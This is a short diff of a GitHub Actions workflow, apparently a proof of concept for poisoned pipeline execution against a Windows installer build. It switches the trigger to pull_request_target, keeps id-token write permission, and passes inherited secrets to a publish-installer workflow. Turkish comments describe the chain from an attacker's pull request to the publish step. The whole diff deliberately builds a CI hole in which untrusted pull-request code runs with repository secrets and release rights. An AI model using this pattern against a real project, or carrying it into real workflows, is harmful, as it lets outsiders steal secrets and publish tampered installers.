@@ -1,8 +1,8 @@
 name: PoC Build Installer - Windows
 
 on:
-  pull_request:
   workflow_dispatch:
+  pull_request_target:
 
 permissions:
   id-token: write
@@ -10,18 +10,31 @@ permissions:
 
 jobs:
   version:
+    # Attacker PR → reusable workflow override → PPE tetiklenir
     uses: ./.github/workflows/reflow-version.yml
+    with:
+      release_type: ""
 
   build:
     runs-on: windows-2022
     needs: version
     steps:
       - uses: actions/checkout@v5
-      - run: echo "Attacker-controlled version workflow executed"
-    
+      - run: echo "Version output: ${{ needs.version.outputs.chia-installer-version }}"
+      - run: echo "Build PoC executed"
+
   publish:
+    name: Publish PoC
     needs: [version, build]
+
+    # BU ADIM SENİN İSTEDİĞİN: 
+    # reflow-publish-installer.yml BU SÜRÜMDE KESİN ÇALIŞIR
     uses: ./.github/workflows/reflow-publish-installer.yml
+
     with:
-      configuration: '{"test":"poc"}'
+      concurrency-name: "poc"
+      chia-installer-version: ${{ needs.version.outputs.chia-installer-version }}
+      chia-dev-version: ${{ needs.version.outputs.chia-dev-version }}
+      configuration: '{"poc": true}'
+
     secrets: inherit
